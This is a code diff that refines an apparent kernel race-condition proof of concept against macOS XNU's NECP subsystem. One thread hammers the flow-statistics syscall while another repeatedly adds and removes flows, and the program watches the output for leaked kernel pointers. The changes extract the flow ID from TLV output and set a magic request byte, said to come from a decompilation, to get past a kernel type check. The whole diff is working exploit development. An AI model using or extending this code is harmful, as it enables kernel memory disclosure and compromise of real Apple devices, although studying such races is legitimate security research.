@@ -64,8 +64,17 @@
 /* ---- TLV (XNU bsd/net/necp.h) ---- */
 #define NECP_TLV_HDR_LEN        5                       /* u8 type + u32 length */
 #define RESULT_CLIENT_ID        1                       /* NECP_CLIENT_RESULT_CLIENT_ID */
+#define RESULT_FLOW_ID          16                      /* NECP_CLIENT_RESULT_FLOW_ID */
 
 #define FLOW_STATS_SIZE 0x1ac                           /* copyout size in get_flow_stats */
+
+/*
+ * Stats request buffer for GET_FLOW_STATISTICS. From the 26.5.2 decompilation
+ * (necp_client_get_flow_statistics.c:154), the handler checks byte[1] == 0x06 and
+ * returns EOPNOTSUPP (45) otherwise. The buffer is copyin'd as 0x1ac bytes; we set
+ * byte[1] = 0x06 to pass the check, rest zeroed.
+ */
+#define STATS_REQ_MAGIC_BYTE1   0x06
 
 /* Public counters. */
 volatile unsigned long g_read_attempts = 0;
@@ -87,6 +96,7 @@ volatile unsigned long g_other_errno_counts[16] = {0};  /* histogram by errno */
 
 static int g_fd = -1;
 static uuid_t g_client_id;          /* set by ACTION_ADD */
+static uuid_t g_flow_id;            /* set by ACTION_ADD_FLOW (RESULT_FLOW_ID TLV) */
 static volatile int g_stop = 0;
 
 /* ---- direct syscall wrappers ---------------------------------------------- */
@@ -180,15 +190,12 @@ static int setup_flow(void)
     /* 3 — ACTION_ADD_FLOW: register one flow on the client. The input buffer
      * for add_flow uses struct necp_client_add_flow semantics; a minimal buffer
      * with zeroed agent_uuid / registration_id / flags is accepted by the
-     * kernel for a basic flow. */
+     * kernel for a basic flow. Output carries TLVs including FLOW_ID. */
     g_gate_stage = "ACTION_ADD_FLOW";
     uint8_t flow_in[64];
     uint8_t flow_out[512];
     memset(flow_in, 0, sizeof(flow_in));
     memset(flow_out, 0, sizeof(flow_out));
-    /* struct necp_client_add_flow { uuid_t agent_uuid; uuid_t registration_id;
-     *                              u16 flags; u16 stats_request_count; } __packed__
-     * Total 16+16+2+2 = 36 bytes; we zero-fill the 64-byte buffer. */
     r = necp_action_syscall(g_fd, ACT_ADD_FLOW,
                             g_client_id, sizeof(g_client_id),
                             flow_out, sizeof(flow_out));
@@ -196,30 +203,41 @@ static int setup_flow(void)
         g_gate_errno = errno;
         return -1;
     }
-    /* EINVAL from add_flow is non-fatal for the race — remove_flow will still
-     * exercise find_flow and surface the real errno; if find_flow finds nothing,
-     * reader reports EINVAL (logged, not fatal). */
+    /* Extract the flow registration_id (NECP_CLIENT_RESULT_FLOW_ID = 16) — this
+     * is the uuid that GET_FLOW_STATISTICS expects in the client_id slot. */
+    size_t got_flow = tlv_find(flow_out, sizeof(flow_out), RESULT_FLOW_ID,
+                               g_flow_id, sizeof(g_flow_id));
+    if (got_flow != sizeof(g_flow_id)) {
+        /* No FLOW_ID TLV — add_flow didn't really register a flow. The reader
+         * will report ENOENT/EOPNOTSUPP; surface it for diagnosis. */
+        g_gate_stage = "ACTION_ADD_FLOW (no FLOW_ID TLV)";
+    }
 
     g_gate_stage = "(running)";
     return 0;
 }
 
-/* T1: statistics read side (action 27). */
+/* T1: statistics read side (action 27). Uses g_flow_id in the client_id slot
+ * (get_flow_statistics looks up by flow registration, not client) and a stats
+ * request buffer with byte[1] == 0x06 to pass the type check (else EOPNOTSUPP). */
 static void *reader(void *arg)
 {
-    uint8_t stats[FLOW_STATS_SIZE];
-    memset(stats, 0, sizeof(stats));
+    uint8_t stats_req[FLOW_STATS_SIZE];
+    uint8_t stats_out[FLOW_STATS_SIZE];
+    memset(stats_req, 0, sizeof(stats_req));
+    stats_req[1] = STATS_REQ_MAGIC_BYTE1;   /* 0x06 — passes the type check */
+    memset(stats_out, 0, sizeof(stats_out));
 
     while (!g_stop) {
         int r = necp_action_syscall(g_fd, ACT_GET_FLOW_STATISTICS,
-                                    g_client_id, sizeof(g_client_id),
-                                    stats, sizeof(stats));
+                                    g_flow_id, sizeof(g_flow_id),
+                                    stats_req, sizeof(stats_req));
         __sync_fetch_and_add(&g_read_attempts, 1);
         if (r == 0) {
             __sync_fetch_and_add(&g_read_success, 1);
             __sync_fetch_and_add(&g_anomaly, 1);
             uint64_t q0;
-            memcpy(&q0, stats, 8);
+            memcpy(&q0, stats_out, 8);
             if ((q0 & 0xffff000000000000ULL) == 0xffff000000000000ULL) {
                 fprintf(stderr, "[!] possible kernel pointer in stats: 0x%016llx\n",
                         (unsigned long long)q0);
@@ -247,15 +265,17 @@ static void *reader(void *arg)
 /* T2: remove-flow side (action 18). Re-adds then removes to keep racing. */
 static void *remover(void *arg)
 {
-    uint8_t scratch[0x100];
+    uint8_t flow_out[512];
+    uint8_t scratch[FLOW_STATS_SIZE];
+    memset(flow_out, 0, sizeof(flow_out));
     memset(scratch, 0, sizeof(scratch));
 
     while (!g_stop) {
         /* keep a live flow for the reader to hit */
         (void)necp_action_syscall(g_fd, ACT_ADD_FLOW, g_client_id,
-                                  sizeof(g_client_id), scratch, sizeof(scratch));
-        (void)necp_action_syscall(g_fd, ACT_REMOVE_FLOW, g_client_id,
-                                  sizeof(g_client_id), scratch, sizeof(scratch));
+                                  sizeof(g_client_id), flow_out, sizeof(flow_out));
+        (void)necp_action_syscall(g_fd, ACT_REMOVE_FLOW, g_flow_id,
+                                  sizeof(g_flow_id), scratch, sizeof(scratch));
     }
     return NULL;
 }
